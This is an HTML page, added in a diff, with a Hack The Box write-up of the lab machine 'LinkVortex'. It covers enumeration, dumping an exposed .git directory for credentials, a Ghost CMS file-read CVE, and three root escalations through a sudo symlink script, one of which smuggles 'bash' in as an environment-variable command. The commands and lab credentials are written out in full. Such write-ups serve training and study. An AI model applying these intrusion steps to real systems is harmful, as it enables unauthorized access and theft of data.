@@ -1,0 +1,433 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>LinkVortex &mdash; HTB Writeup</title>
+<style>
+  :root {
+    --bg: #f7f7f9;
+    --fg: #1d1d1f;
+    --muted: #5a5a5f;
+    --card: #ffffff;
+    --border: #e2e2e6;
+    --code-bg: #f0f0f3;
+    --accent: #7c3aed;
+    --link: #5b21b6;
+  }
+  @media (prefers-color-scheme: dark) {
+    :root {
+      --bg: #121214;
+      --fg: #eaeaec;
+      --muted: #a0a0a6;
+      --card: #1b1b1e;
+      --border: #2d2d31;
+      --code-bg: #0f0f11;
+      --accent: #a78bfa;
+      --link: #c4b5fd;
+    }
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    background: var(--bg);
+    color: var(--fg);
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    line-height: 1.65;
+  }
+  .wrap {
+    max-width: 760px;
+    margin: 0 auto;
+    padding: 2rem 1.25rem 4rem;
+  }
+  header.page-header {
+    display: flex;
+    align-items: center;
+    gap: 1.25rem;
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 1.5rem;
+    margin-bottom: 1.5rem;
+    flex-wrap: wrap;
+  }
+  header.page-header img.machine-icon {
+    width: 96px;
+    height: 96px;
+    border-radius: 50%;
+    flex-shrink: 0;
+  }
+  header.page-header .meta h1 {
+    margin: 0 0 0.35rem;
+    font-size: 1.9rem;
+  }
+  header.page-header .meta .tags {
+    display: flex;
+    gap: 0.5rem;
+    flex-wrap: wrap;
+    margin-top: 0.5rem;
+  }
+  .badge {
+    display: inline-block;
+    font-size: 0.78rem;
+    padding: 0.2rem 0.6rem;
+    border-radius: 999px;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    color: var(--muted);
+  }
+  .badge.difficulty-easy { color: #2e7d32; border-color: #2e7d3255; }
+  @media (prefers-color-scheme: dark) {
+    .badge.difficulty-easy { color: #81c995; }
+  }
+  nav.toc {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 1rem 1.25rem;
+    margin-bottom: 2rem;
+  }
+  nav.toc h2 {
+    margin-top: 0;
+    font-size: 1rem;
+    text-transform: uppercase;
+    letter-spacing: 0.04em;
+    color: var(--muted);
+  }
+  nav.toc ul {
+    margin: 0;
+    padding-left: 1.1rem;
+  }
+  nav.toc li { margin: 0.25rem 0; }
+  nav.toc a { color: var(--link); text-decoration: none; }
+  nav.toc a:hover { text-decoration: underline; }
+  h1, h2, h3 { line-height: 1.3; }
+  h2 {
+    margin-top: 2.5rem;
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 0.3rem;
+  }
+  a { color: var(--link); }
+  p { margin: 1rem 0; }
+  code {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    background: var(--code-bg);
+    padding: 0.15rem 0.4rem;
+    border-radius: 5px;
+    font-size: 0.9em;
+  }
+  pre {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 1rem;
+    overflow-x: auto;
+  }
+  pre code {
+    background: none;
+    padding: 0;
+    font-size: 0.88rem;
+  }
+  img {
+    max-width: 100%;
+    height: auto;
+    border-radius: 8px;
+    border: 1px solid var(--border);
+    display: block;
+    margin: 1.25rem 0;
+  }
+  figure {
+    margin: 1.5rem 0;
+  }
+  figcaption {
+    font-size: 0.85rem;
+    color: var(--muted);
+    text-align: center;
+    margin-top: 0.4rem;
+  }
+  blockquote.callout {
+    border-left: 4px solid var(--accent);
+    background: var(--card);
+    border-radius: 0 8px 8px 0;
+    padding: 0.75rem 1rem;
+    margin: 1.25rem 0;
+  }
+  blockquote.callout .callout-title {
+    font-weight: 600;
+    margin-bottom: 0.3rem;
+  }
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    margin: 1.25rem 0;
+  }
+  th, td {
+    border: 1px solid var(--border);
+    padding: 0.5rem 0.75rem;
+    text-align: left;
+  }
+  th { background: var(--code-bg); }
+  footer {
+    margin-top: 3rem;
+    padding-top: 1rem;
+    border-top: 1px solid var(--border);
+    color: var(--muted);
+    font-size: 0.85rem;
+  }
+
+  :root { --user: #2563eb; --pass: #dc2626; }
+  @media (prefers-color-scheme: dark) {
+    :root { --user: #60a5fa; --pass: #f87171; }
+  }
+  /* Inline commands, paths and filenames: terminal look */
+  code {
+    display: inline;
+    background: #0b0f0b;
+    color: #39ff14;
+    border: 1px solid #1f2a1f;
+    border-radius: 5px;
+    padding: 0.1rem 0.4rem;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 0.88em;
+    word-break: break-word;
+  }
+  /* Commands and replies: terminal box with a Copy button */
+  .terminal-box {
+    background: #000;
+    color: #39ff14;
+    border: 1px solid #1f2a1f;
+    border-radius: 8px;
+    padding: 0.9rem 1rem;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: 0.88rem;
+    white-space: pre-wrap;
+    word-break: break-all;
+    overflow-wrap: break-word;
+  }
+  .terminal-wrapper { margin: 1.25rem 0; }
+  .terminal-header { display: flex; justify-content: flex-end; padding-bottom: 6px; }
+  .copy-btn {
+    font-size: 11px;
+    padding: 4px 10px;
+    border-radius: 4px;
+    cursor: pointer;
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    color: var(--link);
+  }
+  .copy-btn:hover { background: var(--accent); color: var(--bg); }
+  /* Credentials and flags: labelled boxes */
+  fieldset.cred-box, fieldset.flag-box {
+    border: 1px solid var(--border);
+    border-left: 4px solid var(--accent);
+    border-radius: 8px;
+    padding: 0.6rem 1rem 0.9rem;
+    margin: 1.25rem 0;
+    background: var(--card);
+  }
+  fieldset legend {
+    padding: 0 0.4rem;
+    font-size: 0.8rem;
+    font-weight: 600;
+    letter-spacing: 0.04em;
+    text-transform: uppercase;
+    color: var(--accent);
+  }
+  fieldset.flag-box {
+    background: #000;
+    border-color: #1f2a1f;
+    border-left: 4px solid #39ff14;
+    color: #39ff14;
+  }
+  fieldset.flag-box legend { color: #39ff14; }
+  fieldset.flag-box code { background: none; border: none; padding: 0; color: inherit; }
+  /* Usernames and passwords */
+  .user { color: var(--user); font-weight: 600; }
+  .pass { color: var(--pass); font-weight: 600; }
+  code .user { color: #60a5fa; }
+  code .pass { color: #f87171; }
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header class="page-header">
+  <img class="machine-icon" src="/pngs/HTB/Easy/LinkVortex/LinkVortex.png" alt="LinkVortex machine icon from Hack The Box" loading="lazy">
+  <div class="meta">
+    <h1>LinkVortex</h1>
+    <div class="tags">
+      <span class="badge">Hack The Box</span>
+      <span class="badge">Linux</span>
+      <span class="badge difficulty-easy">Easy</span>
+      <span class="badge">Ghost CMS</span>
+      <span class="badge">CVE-2023-40028</span>
+    </div>
+  </div>
+</header>
+
+<nav class="toc">
+  <h2>Contents</h2>
+  <ul>
+    <li><a href="#enumeration">Enumeration</a></li>
+    <li><a href="#foothold">Foothold</a></li>
+    <li><a href="#user">User Access</a></li>
+    <li><a href="#privesc">Privilege Escalation</a></li>
+    <li><a href="#double-symlink">Double Symlink</a></li>
+    <li><a href="#command-injection">Command Injection</a></li>
+    <li><a href="#toctou">TOCTOU</a></li>
+    <li><a href="#theory">Theory</a></li>
+  </ul>
+</nav>
+
+<blockquote class="callout">
+  <div class="callout-title">Key takeaways</div>
+  <ul>
+    <li><strong>Exposed <code>.git</code> directory</strong> &rarr; <strong>git-dumper to get the credentials</strong></li>
+    <li><strong>Vulnerable Ghost CMS v5.58</strong> &rarr; <strong>CVE-2023-40028</strong></li>
+    <li><strong>Misconfigured symlink quarantine tool running with sudo privileges</strong></li>
+  </ul>
+</blockquote>
+
+<h2 id="enumeration">Enumeration</h2>
+<p>I started with a casual <code>nmap</code> scan.</p>
+<div class="terminal-box">sudo nmap -p- --open -sS --min-rate 5000 -Pn -n -vvv 10.129.231.194
+
+22/tcp open  ssh     syn-ack ttl 63
+80/tcp open  http    syn-ack ttl 63</div>
+<p>I visited the landing page but found nothing interesting. Then I searched for subdomains.</p>
+<div class="terminal-box">ffuf -w ~/Downloads/SecLists/Discovery/DNS/subdomains-top1million-5000.txt:FUZZ -u http://linkvortex.htb/ -H 'Host: FUZZ.linkvortex.htb' -fs 230</div>
+<p>I found the <code>dev</code> subdomain and added it to my <code>vhosts</code>. There was nothing interesting there either, so I searched for directories.</p>
+<div class="terminal-box">heyoverhere@HeyOverhere-Laptop:~$ ffuf -w ~/Downloads/SecLists/Discovery/Web-Content/dirsearch.txt -u http://dev.linkvortex.htb/FUZZ</div>
+
+<h2 id="foothold">Foothold</h2>
+<p>I found an exposed <code>.git</code> directory there, so I used the <a href="https://github.com/arthaud/git-dumper">git-dumper</a> tool.</p>
+<div class="terminal-box">git-dumper http://dev.linkvortex.htb/.git /tmp/ghost</div>
+<p>Then I checked the working tree status.</p>
+<div class="terminal-box">git status
+
+Not currently on any branch.
+Changes to be committed:
+  (use "git restore --staged &lt;file&gt;..." to unstage)
+	new file:   Dockerfile.ghost
+	modified:   ghost/core/test/regression/api/admin/authentication.test.js</div>
+<p>I found a set of passwords, but only one is useful.</p>
+<div class="terminal-box">cat ghost/core/test/regression/api/admin/authentication.test.js | grep -i pass
+            const password = 'OctopiFociPilfer45';</div>
+<p>A user named <span class="user">admin</span> was posting on the site, so I tried the <span class="user">admin</span> email and logged in.</p>
+<fieldset class="cred-box">
+  <legend>Credentials</legend>
+  <code><span class="user">admin@linkvortex.htb</span> : <span class="pass">OctopiFociPilfer45</span></code>
+</fieldset>
+
+<h2 id="user">User Access</h2>
+<p>I found that <strong>Ghost CMS v5.58</strong> is vulnerable to <a href="https://github.com/0xyassine/CVE-2023-40028/tree/master">CVE-2023-40028</a>, which is an arbitrary file read. I searched Google for where <code>Ghost</code> keeps its credentials, and it led me to this file.</p>
+<div class="terminal-box">/var/lib/ghost/config.production.json</div>
+<blockquote class="callout">
+  <div class="callout-title">Tip</div>
+  Since this is a Docker container, the file is under the <code>/var/lib/</code> directory. On a normal server it would be under <code>/var/www/</code>.
+</blockquote>
+<p>I found the credentials for SSH.</p>
+<fieldset class="cred-box">
+  <legend>Credentials</legend>
+  <code><span class="user">bob@linkvortex.htb</span> : <span class="pass">fibber-talented-worth</span></code>
+</fieldset>
+<p>I connected and got the user flag.</p>
+<fieldset class="flag-box">
+  <legend>User Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+<h2 id="privesc">Privilege Escalation</h2>
+<p>After we connect, we can check our <code>sudo</code> privileges.</p>
+<div class="terminal-box">sudo -l
+
+    use_pty, env_keep+=CHECK_CONTENT
+
+User bob may run the following commands on linkvortex:
+    (ALL) NOPASSWD: /usr/bin/bash /opt/ghost/clean_symlink.sh *.png</div>
+<p>I read the <code>/opt/ghost/clean_symlink.sh</code> file and found that this script is a symlink quarantine tool.</p>
+<ul>
+  <li>It takes a file path and checks that the path ends in <code>.png</code>.</li>
+  <li>If the file is a symbolic link, it moves that link into a quarantine folder.</li>
+  <li>It prints whatever the link points to.</li>
+</ul>
+<p>There are three different <strong>exploits</strong>.</p>
+<ol>
+  <li>Double symlink</li>
+  <li>Command injection</li>
+  <li>TOCTOU (Time-of-Check to Time-of-Use) race condition</li>
+</ol>
+
+<h2 id="double-symlink">Double Symlink</h2>
+<p>To bypass the restrictions, we have to create two symlinks.</p>
+<div class="terminal-box">bob@linkvortex:~$ ln -s /root/root.txt /home/bob/b
+bob@linkvortex:~$ ln -s /home/bob/b /home/bob/a.png</div>
+<p>The script checks only the first hop of a link (<code>readlink</code>), and it blocks only the <code>/etc</code> and <code>/root</code> directories.</p>
+<blockquote class="callout">
+  <div class="callout-title">Tip</div>
+  Create the files in the <code>/home/bob</code> directory. This double symlink method does not work in <code>/tmp</code>.
+</blockquote>
+<p>To check that the links were created, use this command:</p>
+<div class="terminal-box">bob@linkvortex:~$ ls -l
+lrwxrwxrwx 1 bob  bob 11 Dec  2 13:06 a.png -&gt; /home/bob/b
+lrwxrwxrwx 1 bob  bob 14 Dec  2 13:06 b -&gt; /root/root.txt</div>
+<p>If <code>CHECK_CONTENT</code> is not set, it is false by default, and the script does not print the content.</p>
+<p>We run the exploit and get the flag:</p>
+<div class="terminal-box">bob@linkvortex:~$ CHECK_CONTENT=true sudo bash /opt/ghost/clean_symlink.sh /home/bob/a.png</div>
+<fieldset class="flag-box">
+  <legend>Root Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+<h2 id="command-injection">Command Injection</h2>
+<p>The script runs <code>$CHECK_CONTENT</code> as a command. If <code>CHECK_CONTENT</code> is set to true, the script prints the content. If we set it to anything else, the value runs as a command with the script's privileges.</p>
+<p>We have to create a simple symlink. It does not need to point anywhere.</p>
+<div class="terminal-box">ln -s o.png</div>
+<p>Then we run this command to get a root shell.</p>
+<div class="terminal-box">CHECK_CONTENT=bash sudo bash /opt/ghost/clean_symlink.sh o.png</div>
+<!-- Image file: Pasted image 20261202152712.png -->
+<figure>
+  <img src="/pngs/HTB/Easy/LinkVortex/Pasted%20image%2020261202152712.png" alt="Root shell obtained by running the clean_symlink.sh script with CHECK_CONTENT=bash" loading="lazy">
+  <figcaption>Root shell obtained with <code>CHECK_CONTENT=bash</code></figcaption>
+</figure>
+<fieldset class="flag-box">
+  <legend>Root Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+<h2 id="toctou">TOCTOU</h2>
+<ul>
+  <li>The script checks the target and then acts on the path later.</li>
+  <li>Between those steps, a user with write access to that folder can swap the link for a different one. The check no longer describes what gets moved.</li>
+  <li>This is a classic <strong>bug</strong> in privileged scripts that touch files in shared folders.</li>
+</ul>
+<p>We have to open a new terminal and run a loop that always points to our quarantined file. The file does not exist yet, but it will when we run the command. The loop has to point to the file we want to read, <code>/root/root.txt</code>.</p>
+<div class="terminal-box">while true; do ln -sf /root/root.txt /var/quarantined/test.png; done</div>
+<blockquote class="callout">
+  <div class="callout-title">Tip</div>
+  I added the <code>-f</code> flag to overwrite the file if it already exists.
+</blockquote>
+<p>We create a normal symlink and run the command.</p>
+<div class="terminal-box">ln -s /home/bob/test /home/bob/test.png
+
+CHECK_CONTENT=true sudo bash /opt/ghost/clean_symlink.sh /home/bob/test.png</div>
+<fieldset class="flag-box">
+  <legend>Root Flag</legend>
+  <code>[REDACTED]</code>
+</fieldset>
+
+<h2 id="theory">Theory</h2>
+<p><strong>Why the double symlink does not work in /tmp</strong></p>
+<p>The reason is that <code>Protected Symlinks</code> is enabled.</p>
+<div class="terminal-box">bob@linkvortex:/$ sysctl fs.protected_symlinks
+fs.protected_symlinks = 1</div>
+<p>When a symlink sits in a sticky, world-writable directory like <code>/tmp</code>, the kernel follows it only if one of these is true:</p>
+<ul>
+  <li>the process following it has the same user ID as the link's owner</li>
+  <li>the directory's owner is the link's owner.</li>
+</ul>
+<p>The link <code>/tmp/test</code> is owned by bob, sits in <code>/tmp</code> (owned by root), and is followed by root. Neither condition holds, so the kernel refuses to follow it. The <code>cat</code> command gets "Permission denied", and <code>2&gt;/dev/null</code> hides that message. The script prints <code>"Content:"</code> with nothing after it.</p>
+
+</div>
+<script src="/copy.js"></script>
+<script src="/nav.js"></script>
+</body>
+</html>
